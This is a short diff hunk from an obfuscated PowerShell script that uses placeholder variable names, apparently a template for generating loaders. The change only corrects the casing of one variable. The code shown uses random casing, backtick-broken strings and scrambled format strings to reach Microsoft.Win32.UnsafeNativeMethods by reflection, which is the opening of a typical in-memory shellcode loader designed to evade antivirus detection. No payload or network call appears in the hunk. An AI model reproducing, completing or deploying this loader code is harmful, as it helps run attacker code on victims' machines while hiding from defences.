@@ -1,6 +1,6 @@
 $template_var_name_01 = [aPpDoMain]::CuRrENTdOMaIn;
 $template_var_name_26 = [systEM.RUnTimE.iNterOPserViCEs.mArShal];
-$template_var_name_02 = $TEMPlAtE_VAr_NAMe_01.gEtasseMBlIes();
+$template_var_name_02 = $template_var_name_01.gEtasseMBlIes();
 $template_var_name_04 = ($template_var_name_02 | ? {$_.gLoBalaSsEmbLyCacHe -And $_.locaTIoN.sPliT('\\')[-1].eqUaLS("Sy`st`em.`dl`l") }).GetTyPE(("{4}{0}{2}{6}{5}{1}{8}{7}{3}" -F 'soft.','Nat','Win3' ,'hods','Micro','afe','2.Uns', 'Met','ive') );
 function template_var_name_31 {
     Param ($template_var_name_05, $template_var_name_06)
